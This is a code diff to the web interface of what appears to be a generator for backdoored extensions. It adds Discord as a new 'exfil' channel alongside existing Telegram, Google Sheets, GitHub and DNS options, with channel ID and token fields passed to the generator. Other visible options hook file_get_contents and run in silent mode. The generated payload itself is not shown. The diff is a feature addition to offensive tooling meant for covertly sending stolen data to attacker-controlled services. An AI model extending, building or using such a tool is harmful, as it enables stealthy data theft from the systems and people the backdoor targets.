@@ -97,6 +97,18 @@
                 </div>
                 <div style="margin-bottom: 12px;">
                     <label style="display: flex; align-items: center; color: #5d688c; cursor: pointer;">
+                        <input type="radio" name="exfilOption" id="callDiscord" value="discord" style="margin-right: 8px; cursor: pointer;">
+                        Call Discord
+                    </label>
+                </div>
+                <div style="margin-bottom: 12px;">
+                    <label style="display: flex; align-items: center; color: #5d688c; cursor: pointer;">
+                        <input type="radio" name="exfilOption" id="callDiscordDebug" value="discorddebug" style="margin-right: 8px; cursor: pointer;">
+                        Call Discord with debugging enabled
+                    </label>
+                </div>
+                <div style="margin-bottom: 12px;">
+                    <label style="display: flex; align-items: center; color: #5d688c; cursor: pointer;">
                         <input type="radio" name="exfilOption" id="exfilNothing" value="" style="margin-right: 8px; cursor: pointer;">
                         Nothing
                     </label>
@@ -130,6 +142,17 @@
                     <div>
                         <label for="githubRepo" style="display: block; color: #5d688c; margin-bottom: 6px;">GitHub Repo</label>
                         <input type="text" id="githubRepo" placeholder="e.g. my-repository" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
+                    </div>
+                </div>
+                <!-- Discord Fields Container -->
+                <div id="discordFields" style="display: none; margin-top: 12px; padding: 12px; border: 1px solid #e2e8f0; border-radius: 8px; background: #f8fafc;">
+                    <div style="margin-bottom: 10px;">
+                        <label for="discordChannelId" style="display: block; color: #5d688c; margin-bottom: 6px;">Discord Channel ID</label>
+                        <input type="text" id="discordChannelId" placeholder="e.g. 123456789012345678" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
+                    </div>
+                    <div>
+                        <label for="discordResetToken" style="display: block; color: #5d688c; margin-bottom: 6px;">Discord Reset Token</label>
+                        <input type="text" id="discordResetToken" placeholder="e.g. ds_token_xxx" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
                     </div>
                 </div>
             </div>
@@ -202,11 +225,19 @@ function toggleDnsFields() {
     dnsFields.style.display = shouldShow ? 'block' : 'none';
 }
 
+function toggleDiscordFields() {
+    const exfilOption = document.querySelector('input[name="exfilOption"]:checked');
+    const discordFields = document.getElementById('discordFields');
+    const shouldShow = exfilOption && (exfilOption.value === 'discord' || exfilOption.value === 'discorddebug');
+    discordFields.style.display = shouldShow ? 'block' : 'none';
+}
+
 document.querySelectorAll('input[name="exfilOption"]').forEach((radio) => {
     radio.addEventListener('change', () => {
         toggleTelegramFields();
         toggleGsheetFields();
         toggleGithubFields();
+        toggleDiscordFields();
         toggleDnsFields();
     });
 });
@@ -214,6 +245,7 @@ document.querySelectorAll('input[name="exfilOption"]').forEach((radio) => {
 toggleTelegramFields();
 toggleGsheetFields();
 toggleGithubFields();
+toggleDiscordFields();
 toggleDnsFields();
 
 async function generateExtension() {
@@ -233,7 +265,9 @@ async function generateExtension() {
     const encodingAlphabet = document.getElementById('encodingAlphabet');
     const dnsResolverIp = document.getElementById('dnsResolverIp');
     const exfilOption = document.querySelector('input[name="exfilOption"]:checked');
-    
+    const discordChannelId = document.getElementById('discordChannelId');
+    const discordResetToken = document.getElementById('discordResetToken');
+
     // Check if both checkboxes are selected
     if (modifyFileGetContents.checked && modifyCustom.checked) {
         alert('Error: Please select only one modification option.');
@@ -308,6 +342,21 @@ async function generateExtension() {
                 url += '&alphabet=' + encodeURIComponent(alphabet);
                 url += '&resolver=' + encodeURIComponent(resolver);
             }
+
+            if (exfilValue === 'discord' || exfilValue === 'discorddebug') {
+                const chanId = (discordChannelId.value || '').trim();
+                const resetTok = (discordResetToken.value || '').trim();
+                
+                if (!chanId || !resetTok) {
+                    alert('Discord Channel ID and Reset Token are required.');
+                    btn.disabled = false;
+                    btn.style.opacity = '1';
+                    return;
+                }
+                url += '&discord_channel_id=' + encodeURIComponent(chanId);
+                url += '&discord_reset_token=' + encodeURIComponent(resetTok);
+            }
+
         }
         
         if (silentMode.checked) {
